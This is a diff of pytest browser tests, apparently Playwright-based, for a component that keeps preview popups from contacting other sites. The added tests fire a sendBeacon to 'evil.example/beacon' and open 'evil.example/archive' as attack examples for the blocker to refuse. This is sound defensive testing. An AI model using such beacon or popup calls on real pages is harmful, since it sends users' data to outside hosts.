@@ -1182,14 +1182,22 @@ def test_the_browser_holds_the_first_request_of_a_document_popup(browser):
         assert "Document" in watch.refused
 
 
-@pytest.mark.parametrize("inside", ["grandchild", "subframe"])
+@pytest.mark.parametrize("inside", ["grandchild", "subframe", "subframe_with_busy_tab"])
 def test_a_preview_cannot_open_another_site_in_a_tab_or_frame(browser, inside):
     with browser.new_context(offline=True) as ctx:
         pg = ctx.new_page()
+        if inside == "subframe_with_busy_tab":
+            other = ctx.new_page()
         with pg.expect_popup() as opened:
             pg.evaluate("() => { window.open('about:blank'); }")
         preview = opened.value
         with pytest.raises(site.PeriodUnsafe) as stopped, site._StaysOnHost(pg) as watch:
+            if inside == "subframe_with_busy_tab":
+                other.evaluate("""() => setTimeout(() => {
+                    const end = Date.now() + 6000;
+                    while (Date.now() < end) {}
+                }, 0)""")
+                pg.wait_for_timeout(300)
             if inside == "grandchild":
                 preview.evaluate("() => { window.open('https://evil.example/archive'); }")
             else:
@@ -1204,6 +1212,25 @@ def test_a_preview_cannot_open_another_site_in_a_tab_or_frame(browser, inside):
                 pg.wait_for_timeout(100)
         assert "Document" in watch.refused and stopped.value.list_unread
         assert not preview.is_closed()
+
+
+def test_a_new_preview_cannot_send_a_beacon_off_site(browser):
+    with browser.new_context(offline=True) as ctx:
+        pg = ctx.new_page()
+        url = SIGNED_IN + "/preview"
+        ctx.route(url, lambda route: route.fulfill(content_type="text/html", body="<p>Preview</p>"))
+        with pytest.raises(site.PeriodUnsafe) as stopped, site._StaysOnHost(pg, document=True) as watch:
+            with pg.expect_popup() as opened:
+                pg.evaluate("url => { window.open(url); }", url)
+            preview = opened.value
+            preview.wait_for_load_state()
+            ctx.unroute(url)
+            assert preview.evaluate("navigator.sendBeacon('https://evil.example/beacon', 'x')")
+            for _ in range(20):
+                if watch.refused:
+                    break
+                pg.wait_for_timeout(100)
+        assert watch.refused == ["Ping"] and stopped.value.list_unread
 
 
 def test_a_statement_button_in_a_historical_form_is_not_pressed(open_site, tmp_path, monkeypatch):
@@ -1491,6 +1518,29 @@ def test_a_preview_cannot_borrow_a_list_post_and_its_refusal_counts(opening):
     assert site.unproven_periods(docs) == (0, 0, 1)
 
 
+def test_a_beacon_is_paused_and_counted_only_in_the_statements_tabs(opening):
+    browser, _ = _tabs(opening)
+    docs = site._Found()
+    with site._keeping(opening, docs), site._StaysOnHost(opening) as watch:
+        patterns = next(call.args[1]["patterns"] for call in browser.send.call_args_list
+                        if call.args[0] == "Fetch.enable")
+        assert "Ping" in {pattern["resourceType"] for pattern in patterns}
+        url = "https://other.example/beacon"
+        assert _paused(browser, url, kind="Ping", frame="other") == "Fetch.continueRequest"
+        assert _paused(browser, url, kind="Ping", frame="preview") == "Fetch.failRequest"
+    assert watch.refused == ["Ping"] and site.unproven_periods(docs) == (0, 0, 1)
+
+
+def test_an_unanswered_pause_stops_the_watch_and_keeps_the_partial_list(opening, monkeypatch):
+    browser, _ = _tabs(opening)
+    docs = site._Found()
+    with pytest.raises(site.PeriodUnsafe) as stopped, site._keeping(opening, docs):
+        with site._StaysOnHost(opening) as watch:
+            monkeypatch.setattr(watch, "_answer", lambda *args: None)
+            _paused(browser, SIGNED_IN + "/preview", method="GET", frame="preview")
+    assert stopped.value.list_unread and stopped.value.partial is docs
+
+
 def test_a_refused_request_in_a_nested_preview_leaves_the_list_partial(opening):
     browser, tabs = _tabs(opening)
     tabs[:0] = [{"targetId": "last", "type": "page", "openerId": "middle"},
@@ -1509,9 +1559,11 @@ def test_only_a_frame_in_a_preview_counts_against_the_list(opening, separate):
     browser, tabs = _tabs(opening)
     tabs.append({"targetId": "unrelated", "type": "iframe", "parentId": "other"})
     work = opening.context.new_cdp_session.return_value
-    preview, outer = Mock(), Mock()
+    other, preview, outer = Mock(), Mock(), Mock()
+    other.opener.return_value = None
+    preview.opener.return_value = opening
     preview.frames = [preview.main_frame, outer]
-    opening.context.pages = [opening, preview]
+    opening.context.pages = [opening, other, preview]
     child, nested = Mock(), Mock()
     sessions = {opening: work, preview: child}
     opening.context.new_cdp_session.side_effect = sessions.__getitem__
